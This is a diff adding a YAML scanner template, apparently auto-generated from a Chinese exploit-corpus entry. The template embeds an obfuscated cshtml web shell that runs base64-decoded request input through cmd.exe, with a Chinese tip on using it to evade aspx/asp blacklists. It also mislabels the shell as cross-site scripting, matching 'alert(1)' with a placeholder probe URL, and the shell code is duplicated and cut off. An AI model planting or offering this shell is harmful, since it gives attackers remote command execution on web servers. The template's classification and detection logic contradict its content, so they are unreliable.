@@ -1,0 +1,91 @@
+Id:
+VulnIde: 'vuln-Tss-20364'
+Name: 'cshtml脚本'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/test.cshtml?content=base64传入，'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cshtml脚本
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Cp data-lake-id="u45f065fe" id="u45f065fe"%3E%3Cspan data-lake-id="ub9fc557d" id="ub9fc557d"%3E有时候目标黑名单了aspx、asp、asmx，我们就可以用cshtml脚本去玩了%3C/span%3E%3C/p%3E%3Cp data-lake-id="u7655dfc5" id="u7655dfc5"%3E%3Cspan data-lake-id="uf52df96a" id="uf52df96a"%3E虽然输入是加密了输入，但是输出流是明文的。%3C/span%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E@{
+   if (System.Web.HttpContext.Current.Request["content"] != null)
+   {
+   String content = System.Text.Encoding.GetEncoding("utf-8").GetString(Convert.FromBase64String(System.Web.HttpContext.Current.Request["content"]));
+   System.Diagnostics.Process p = new System.Diagnostics.Process();
+   p.StartInfo.FileName = "c@m@d.e@x@e".Replace("@", "");
+   p.StartInfo.Arguments = "/c " + content;
+   p.StartInfo.UseShellExecute = false;
+   p.StartInfo.RedirectStandardOutput = true;
+   p.StartInfo.RedirectStandardError = true;
+   p.Start();
+   byte[] data = System.Text.Encoding.Default.GetBytes(p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd());
+   System.Web.HttpContext.C
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-65161）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=165161
+  https://file.xsssql.com/ueditor/php/upload/image/20250816/1755345870519385.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cshtml脚本
+    Description: |
+      【语料描述】cshtml脚本
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Cp data-lake-id="u45f065fe" id="u45f065fe"%3E%3Cspan data-lake-id="ub9fc557d" id="ub9fc557d"%3E有时候目标黑名单了aspx、asp、asmx，我们就可以用cshtml脚本去玩了%3C/span%3E%3C/p%3E%3Cp data-lake-id="u7655dfc5" id="u7655dfc5"%3E%3Cspan data-lake-id="uf52df96a" id="uf52df96a"%3E虽然输入是加密了输入，但是输出流是明文的。%3C/span%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E@{
+       if (System.Web.HttpContext.Current.Request["content"] != null)
+       {
+       String content = System.Text.Encoding.GetEncoding("utf-8").GetString(Convert.FromBase64String(System.Web.HttpContext.Current.Request["content"]));
+       System.Diagnostics.Process p = new System.Diagnostics.Process();
+       p.StartInfo.FileName = "c@m@d.e@x@e".Replace("@", "");
+       p.StartInfo.Arguments = "/c " + content;
+       p.StartInfo.UseShellExecute = false;
+       p.StartInfo.RedirectStandardOutput = true;
+       p.StartInfo.RedirectStandardError = true;
+       p.Start();
+       byte[] data = System.Text.Encoding.Default.GetBytes(p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd());
+       System.Web.HttpContext.C
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-65161）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-65161)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-65161). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
